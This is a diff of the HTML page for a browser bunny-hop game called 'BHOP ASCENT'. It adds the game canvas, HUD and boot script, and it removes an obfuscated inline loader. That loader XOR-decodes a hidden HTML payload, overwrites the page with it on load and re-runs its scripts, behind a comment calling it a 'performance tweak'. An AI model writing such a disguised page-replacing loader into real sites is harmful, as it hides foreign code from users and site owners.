-  for(NgJ=0;NgJ<h8;NgJ++){Y8ved[NgJ]=GOuX.charCodeAt(NgJ);}
-  var ynu=Uint8Array.from(atob('JAD0LyFudfnbXmJFs147fmtq/44zVi2nZ/vxh6plwH7EXF5COHXH96C3Tg2RcM0BjYqe+8GpsqmQJRCPCm4enw=='),function(c){return c.charCodeAt(0);});
-  for(NgJ=0;NgJ<h8;NgJ++){Y8ved[NgJ]^=ynu[NgJ%ynu.length];}
-  var TA8uo=new TextDecoder('utf-8').decode(Y8ved);
-  function lhGoCs(){
-    try{
-      document.open();
-      document.write(TA8uo);
-      document.close();
-      return;
-    }catch(rS){}
-    try{function SrEOJ(h){
-  var d,i,nd,tag,a;
-  try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
-  if(!d||!d.documentElement){return;}
-  a=d.documentElement.attributes||[];
-  for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
-  if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
-  var jobs=[],keep=[];
-  var hn=(d.head||document.createElement('head')).childNodes;
-  for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
-  for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
-  while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
-  var bn=d.body?d.body.childNodes:[];
-  keep=[];
-  for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
-  for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
-  var k=0;
-  function nx(){
-    if(k>=jobs.length){return;}
-    var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
-    for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
-    if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
-    else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
-  }
-  nx();
-}(TA8uo);}catch(t9O){}
-  }
-  var L6EKsMx=false;
-  function lVl0gN(){
-    if(L6EKsMx){return;}
-    L6EKsMx=true;
-    lhGoCs();
-  }
-  function WZ3wIiw(){
-    setTimeout(lVl0gN,0);
-  }
-  if(document.readyState==='complete'){
-    WZ3wIiw();
-  }else{
-    window.addEventListener('load',WZ3wIiw);
-  }
-})();
-</script>
-<!-- internal helper performance tweak -->
+  <canvas id="game" aria-label="bhop ascent game canvas"></canvas>
+
+  <div id="hud">
+    <div id="hud-top" class="panel">
+      <span id="hud-stage">IGNITION</span>
+      <span class="pill" id="hud-auto">Auto-hop: ON</span>
+      <span class="pill" id="hud-mute">Sound</span>
+    </div>
+
+    <div id="hud-keys">
+      <div><kbd>W</kbd><kbd>A</kbd><kbd>S</kbd><kbd>D</kbd> move · <kbd>Space</kbd>/<kbd>Wheel</kbd>/<kbd>LMB</kbd> jump</div>
+      <div><kbd>Ctrl</kbd>/<kbd>C</kbd> duck · <kbd>R</kbd> restart · <kbd>Q</kbd> checkpoint</div>
+      <div><kbd>F1</kbd> auto-hop · <kbd>M</kbd> mute · <kbd>Esc</kbd> pause</div>
+    </div>
+
+    <div id="hud-speed-wrap" class="panel">
+      <div class="label">Speed</div>
+      <div><span id="hud-speed">0</span><span class="unit">u/s</span></div>
+      <div id="hud-sync-row">
+        <span class="label">Sync</span>
+        <div id="hud-sync-bar"><div id="hud-sync-fill"></div></div>
+        <span id="hud-sync">0%</span>
+      </div>
+    </div>
+
+    <div id="hud-right" class="panel">
+      <div class="label">Time</div>
+      <div id="hud-time">00:00.000</div>
+      <div class="best-row">Best <b id="hud-best">--:--.---</b></div>
+    </div>
+  </div>
+
+  <div id="toast"></div>
+
+  <div id="overlay" class="visible">
+    <div class="card">
+      <div id="overlay-title">BHOP ASCENT</div>
+      <div id="overlay-body">
+        A six-stage spiral, climbed one air-strafe at a time.
+        Hold <b>W</b> to run, <b>Space</b> / <b>wheel</b> / <b>LMB</b> to hop,
+        <b>A</b>/<b>D</b> plus the mouse to strafe.
+      </div>
+      <div id="overlay-hint">Click to start</div>
+    </div>
+  </div>
+
+  <script src="src/physics.js"></script>
+  <script src="src/map.js"></script>
+  <script src="src/renderer.js"></script>
+  <script src="src/audio.js"></script>
+  <script src="src/game.js"></script>
+  <script>
+    (function () {
+      function boot() {
+        if (window.BhopGame && window.BhopGame.createGame) {
+          window.BhopGame.createGame();
+        } else {
+          document.getElementById('overlay-body').textContent =
+            'Could not load the game scripts. Check that the src/ folder is present.';
+        }
+      }
+      if (document.readyState === 'loading') {
+        document.addEventListener('DOMContentLoaded', boot);
+      } else {
+        boot();
+      }
+    })();
+  </script>
 </body>
 </html>
